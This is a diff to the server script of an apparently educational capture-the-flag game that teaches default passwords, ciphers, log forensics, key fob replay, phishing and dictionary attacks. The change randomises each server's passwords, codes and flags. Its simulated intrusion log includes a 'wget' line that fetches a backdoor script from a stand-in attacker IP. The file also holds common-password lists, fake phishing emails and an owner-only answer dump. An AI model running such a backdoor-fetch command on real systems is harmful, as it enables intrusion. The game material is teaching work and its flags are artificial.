@@ -1,6 +1,40 @@
 -- Levels: missions, devices, passwords and flags. SERVER ONLY: it lives in ServerScriptService,
 -- so players' clients can never read it. Every password and code here is made up for the game.
+--
+-- The secrets are NOT fixed: every server rolls new ones (below), and World writes them onto the
+-- clues around town. Reading this file tells you how each puzzle works, never the answer.
+-- The place owner can type 'secrets' at any terminal to see this server's values.
 local C = require(script.Parent:WaitForChild("Cipher"))
+
+local rng = Random.new()
+local function pick(t) return t[rng:NextInteger(1, #t)] end
+local function hex4() return string.format("%04x", rng:NextInteger(0, 65535)) end
+local function code4(avoid)
+	local c
+	repeat c = tostring(rng:NextInteger(1000, 9999)) until not (avoid and table.find(avoid, c))
+	return c
+end
+
+local WORDLIST = { "sunshine", "princess", "football", "letmein", "monkey", "dragon", "shadow", "master", "qwerty", "iloveyou", "password1", "123456" }
+local S = {}
+S.dog = pick({ "Fluffy", "Biscuit", "Pepper", "Max", "Bella", "Rocky", "Daisy", "Buddy", "Luna", "Coco", "Muffin", "Ziggy" })
+S.year = tostring(rng:NextInteger(2004, 2021))
+S.kevin = S.dog .. S.year
+S.router = pick({ "admin", "password", "1234", "default", "router" })
+S.door = code4()
+S.shift = rng:NextInteger(2, 9)
+S.ip = "203.0.113." .. rng:NextInteger(10, 250)
+S.fobLock = hex4() .. " " .. hex4()
+repeat S.fobUnlock = hex4() .. " " .. hex4() until S.fobUnlock ~= S.fobLock
+S.taxiPin = code4()
+S.lift = code4()
+S.fake1 = code4({ S.lift })
+S.fake2 = code4({ S.lift, S.fake1 })
+S.hashWord = pick(WORDLIST)
+-- bomb: rule 1 (serial ends in a letter) = blue, rule 2 (even) = yellow, rule 3 (four wires) = the green beacon
+S.serial = "CT-4X" .. pick({ "7", "3", "5", "9", "2", "4", "6", "8", "K", "Q", "Z" })
+local last = S.serial:sub(-1)
+S.wire = last:match("%a") and "blue" or (tonumber(last) % 2 == 0) and "yellow" or "green"
 
 local L = {}
 
@@ -10,13 +44,13 @@ L.missions = {
 		flag = "FLAG{default_passwords_are_dangerous}" },
 	{ id = "L2", name = "Level 2: Cipher Cottage", topic = "Codebreaking", xp = 200, where = "North-east side of the ring",
 		brief = "Grandma hides everything in codes. Crack the door code, then decode her four messages.",
-		flag = "FLAG{never_roll_your_own_crypto}" },
+		flag = "FLAG{never_roll_your_own_crypto}", proof = { "word one is never", "word two is roll", "word three is your", "word four is own_crypto" } },
 	{ id = "L4", name = "Level 4: The Web Lab", topic = "Websites and cookies", xp = 250, where = "East side of the ring",
 		brief = "A smart home's web dashboard has a hidden admin panel. Read the page source, follow the clues, and get in.",
 		flag = "FLAG{never_trust_a_cookie}" },
 	{ id = "L5", name = "Level 5: The Detective Den", topic = "Logs and forensics", xp = 300, where = "South-west side of the ring",
 		brief = "Someone broke into a server last night. Dig through the login log and name the attacker's IP address.",
-		flag = "FLAG{203_0_113_66}" },
+		flag = "FLAG{" .. S.ip:gsub("%.", "_") .. "}", proof = { "Accepted password for admin from " .. S.ip } },
 	{ id = "L6", name = "Level 6: The Key Fob", topic = "Radio replay attacks", xp = 200, where = "Race track pits: up the road, then west past the mansion",
 		brief = "A supercar sits locked in the race track pits. Its key fob talks to it by radio. Listen in, then make the car think you're the owner.",
 		flag = "FLAG{replay_attack_unlocked}" },
@@ -39,7 +73,7 @@ L.hosts = {
 	["pw-door"] = {
 		title = "SMARTLOCK 3000",
 		banner = "Front door, Smith residence. Login required: login <user> <password>",
-		users = { kevin = "Fluffy2009" },
+		users = { kevin = S.kevin },
 		onSuccess = "open:PasswordHouse", successText = "The front door slides open.",
 		trap = "pw-lockout",
 		hint = "Who lives here? Check the mailbox. What would they use as a password? The yard has clues.",
@@ -57,10 +91,10 @@ L.hosts = {
 	router = {
 		title = "ROUTER R7", ip = "192.168.1.1",
 		banner = "Router admin panel. Login required: login <user> <password>",
-		users = { admin = "admin" },
+		users = { admin = S.router },
 		protectedFiles = {
 			["flag.txt"] = "FLAG{default_passwords_are_dangerous}\nSubmit it at Cyber HQ.",
-			["config.txt"] = "wifi_name: SmithFamily\nwifi_password: Fluffy2009   <- same password again...\nremote_admin: ON",
+			["config.txt"] = "wifi_name: SmithFamily\nwifi_password: " .. S.kevin .. "   <- same password again...\nremote_admin: ON",
 		},
 		trap = "pw-router",
 		hint = "Devices often ship with a default login printed on a sticker. Can you see the router through the glass?",
@@ -70,7 +104,7 @@ L.hosts = {
 	["cipher-door"] = {
 		title = "COMBINATION LOCK",
 		banner = "A heavy lock. Enter the code: unlock <code>",
-		code = "4242",
+		code = S.door,
 		onSuccess = "open:CipherCottage", successText = "The cottage door creaks open.",
 		trap = "cage",
 		hint = "The chalkboard text is base64 (letters, numbers, and often = at the end). Try: decode b64 <text>",
@@ -82,7 +116,7 @@ L.hosts = {
 			["readme.txt"] = "Four secret messages, each hidden a different way.\nTools: decode b64 <text> | decode rot13 <text> | decode hex <text> | caesar <shift> <text>\nJoin the four words with underscores: FLAG{word1_word2_word3_word4}",
 			["msg1.txt"] = C.rot13("word one is never"),
 			["msg2.txt"] = C.hexenc("word two is roll"),
-			["msg3.txt"] = C.caesar("word three is your", 3),
+			["msg3.txt"] = C.caesar("word three is your", S.shift),
 			["msg4.txt"] = C.b64enc("word four is own_crypto"),
 		},
 		hint = "One message per tool. For the Caesar one, Grandma's favourite number is on the wall, and you need to shift BACK.",
@@ -116,9 +150,9 @@ L.hosts = {
 				add("21:02:11", "Accepted password for kevin from 192.168.1.20")
 				for i = 1, 6 do add(string.format("22:%02d:%02d", 10 + i, i * 7 % 60), "Failed password for root from 198.51.100.23") end
 				add("22:31:40", "Accepted password for kevin from 192.168.1.20")
-				for i = 1, 12 do add(string.format("23:%02d:%02d", 20 + i, i * 13 % 60), "Failed password for admin from 203.0.113.66") end
-				add("23:33:05", "Accepted password for admin from 203.0.113.66")
-				add("23:34:12", "admin ran: wget http://203.0.113.66/backdoor.sh")
+				for i = 1, 12 do add(string.format("23:%02d:%02d", 20 + i, i * 13 % 60), "Failed password for admin from " .. S.ip) end
+				add("23:33:05", "Accepted password for admin from " .. S.ip)
+				add("23:34:12", "admin ran: wget http://" .. S.ip .. "/backdoor.sh")
 				add("23:59:59", "Failed password for guest from 192.0.2.14")
 				return table.concat(lines, "\n")
 			end)(),
@@ -130,8 +164,8 @@ L.hosts = {
 	["car-fob"] = {
 		title = "SNIFFER 433",
 		banner = "A software radio someone left next to the supercar. It can listen to key fobs. Try: sniff",
-		sniff = "Listening on 433.92 MHz... captured 4 packets from the owner's key fob:\n\n  [09:14:02]  LOCK     a3f1 9c2e\n  [13:47:55]  UNLOCK   7be0 41d5\n  [13:52:31]  LOCK     a3f1 9c2e\n  [17:20:08]  UNLOCK   7be0 41d5\n\nSend a code yourself with: replay <code>",
-		code = "7be041d5",
+		sniff = "Listening on 433.92 MHz... captured 4 packets from the owner's key fob:\n\n  [09:14:02]  LOCK     " .. S.fobLock .. "\n  [13:47:55]  UNLOCK   " .. S.fobUnlock .. "\n  [13:52:31]  LOCK     " .. S.fobLock .. "\n  [17:20:08]  UNLOCK   " .. S.fobUnlock .. "\n\nSend a code yourself with: replay <code>",
+		code = S.fobUnlock:gsub(" ", ""),
 		onSuccess = "carkey:Supercar",
 		successText = "*beep beep* The supercar's lights flash and the doors unlock!\nFLAG{replay_attack_unlocked}\n\nThis fob sends the SAME code every time, so a recording works forever. Real cars use rolling codes: every press sends a new code, so a replayed one is rejected.\nThe car is yours now: press E on it to drive.",
 		trap = "car-alarm",
@@ -145,9 +179,9 @@ L.hosts = {
 		taxi = true,
 		files = {
 			["readme.txt"] = "CyberCab autopilot v2.1\nstops         list the stops\nride <stop>   drive there\nService technicians: settings are in service.cfg",
-			["service.cfg"] = "# CyberCab service settings\n# TODO: take the tech login out of this file before the cabs go live!\ntech_user = tech\ntech_pin  = 4417\nturbo     = off   (techs only: 'turbo on')",
+			["service.cfg"] = "# CyberCab service settings\n# TODO: take the tech login out of this file before the cabs go live!\ntech_user = tech\ntech_pin  = " .. S.taxiPin .. "\nturbo     = off   (techs only: 'turbo on')",
 		},
-		users = { tech = "4417" },
+		users = { tech = S.taxiPin },
 		successText = "Service mode unlocked. Try 'turbo on'.",
 		trap = "taxi-eject",
 		hint = "Read the files. Technicians sometimes leave their login in a config file...",
@@ -165,11 +199,11 @@ L.hosts = {
 		title = "LOBBY MAIL",
 		banner = "The lobby's mail terminal. The lift code is in this week's email from the Tower admin. Type 'ls'.",
 		files = {
-			["email1.txt"] = "From: IT Support <support@tower-helpdesk.net>\nSubject: URGENT!!! account deleted in 10 minutes\n\nVerify NOW with the lift code 1337 and reply with your password!!!",
-			["email2.txt"] = "From: Tower Admin <admin@thetower.local>\nSubject: Weekly lift code\n\nHi all, the lift code this week is 7714. Don't share it outside the building.\n- Admin",
-			["email3.txt"] = "From: Tower Admin <admin@thetovver.local>\nSubject: NEW lift code, use it right now\n\nThe code changed! Use 9001 immediately.",
+			["email1.txt"] = "From: IT Support <support@tower-helpdesk.net>\nSubject: URGENT!!! account deleted in 10 minutes\n\nVerify NOW with the lift code " .. S.fake1 .. " and reply with your password!!!",
+			["email2.txt"] = "From: Tower Admin <admin@thetower.local>\nSubject: Weekly lift code\n\nHi all, the lift code this week is " .. S.lift .. ". Don't share it outside the building.\n- Admin",
+			["email3.txt"] = "From: Tower Admin <admin@thetovver.local>\nSubject: NEW lift code, use it right now\n\nThe code changed! Use " .. S.fake2 .. " immediately.",
 		},
-		code = "7714", trapCodes = { "1337", "9001" }, trapCodeTrap = "gas",
+		code = S.lift, trapCodes = { S.fake1, S.fake2 }, trapCodeTrap = "gas",
 		onSuccess = "lift:2", successText = "Lift unlocked.\nMASTER PASSWORD, piece 1 of 4: Never",
 		trap = "gas",
 		hint = "Only one email really came from the admin. Read the sender's address letter by letter.",
@@ -179,10 +213,10 @@ L.hosts = {
 		banner = "The admin's password is stored as a hash. Type 'ls'.",
 		files = {
 			["readme.txt"] = "Passwords are never stored as plain text, only as hashes.\nA hash is one-way: you can't reverse it, but you CAN hash guesses and compare.\nUse: hash <word>",
-			["shadow.txt"] = "admin:" .. C.hash("dragon"),
-			["wordlist.txt"] = "sunshine\nprincess\nfootball\nletmein\nmonkey\ndragon\nshadow\nmaster\nqwerty\niloveyou\npassword1\n123456",
+			["shadow.txt"] = "admin:" .. C.hash(S.hashWord),
+			["wordlist.txt"] = table.concat(WORDLIST, "\n"),
 		},
-		users = { admin = "dragon" },
+		users = { admin = S.hashWord },
 		onSuccess = "lift:3", successText = "Lift unlocked.\nMASTER PASSWORD, piece 2 of 4: Trust",
 		trap = "laser",
 		hint = "Hash each word in wordlist.txt until one matches the hash in shadow.txt. That's a dictionary attack.",
@@ -200,9 +234,9 @@ L.hosts = {
 		title = "BOMB CONTROL",
 		banner = "A bomb is wired to the lift. Reading the defuse sheet starts the timer. Type 'ls'.",
 		files = {
-			["bomb.txt"] = "SERIAL: CT-4X7    WIRES: red, blue, green, yellow\n\nFollow the FIRST rule that applies:\n1. If the serial number ends in a letter, cut blue.\n2. If there is a yellow wire and the serial ends in an even number, cut yellow.\n3. If there are exactly four wires, cut the wire that is the same colour as the beacon on top of this tower.\n4. Otherwise cut red.\n\nType: cut <colour>",
+			["bomb.txt"] = "SERIAL: " .. S.serial .. "    WIRES: red, blue, green, yellow\n\nFollow the FIRST rule that applies:\n1. If the serial number ends in a letter, cut blue.\n2. If there is a yellow wire and the serial ends in an even number, cut yellow.\n3. If there are exactly four wires, cut the wire that is the same colour as the beacon on top of this tower.\n4. Otherwise cut red.\n\nType: cut <colour>",
 		},
-		bomb = { wire = "green" },
+		bomb = { wire = S.wire },
 		onSuccess = "lift:5", successText = "The lift to the roof opens.\nMASTER PASSWORD, piece 4 of 4: Client",
 		hint = "Work through the rules in order. You saw the beacon on your way in.",
 	},
@@ -215,5 +249,21 @@ L.hosts = {
 		hint = "Never + Trust + The + Client. It's also the golden rule of game security: never trust the client.",
 	},
 }
+
+-- this server's answers, for the place owner's 'secrets' command
+L.secrets = S
+function L.secretsText()
+	local vault = game:GetService("ServerStorage"):GetAttribute("VaultCode")
+	return table.concat({
+		"THIS SERVER'S SECRETS (owner only)",
+		"L1  door: login kevin " .. S.kevin .. "   router: login admin " .. S.router,
+		"L2  door code: " .. S.door .. "   Caesar shift: " .. S.shift .. " (caesar -" .. S.shift .. ")",
+		"L5  attacker: " .. S.ip .. "   flag: FLAG{" .. S.ip:gsub("%.", "_") .. "}",
+		"L6  replay " .. S.fobUnlock .. "   (lock code " .. S.fobLock .. ")",
+		"L3  vault code: " .. tostring(vault or "?"),
+		"Taxi  login tech " .. S.taxiPin,
+		"Tower  lift " .. S.lift .. " (traps " .. S.fake1 .. ", " .. S.fake2 .. ")   hash word: " .. S.hashWord .. "   serial " .. S.serial .. " -> cut " .. S.wire .. "   lava: unlock 5   root: NeverTrustTheClient",
+	}, "\n")
+end
 
 return L
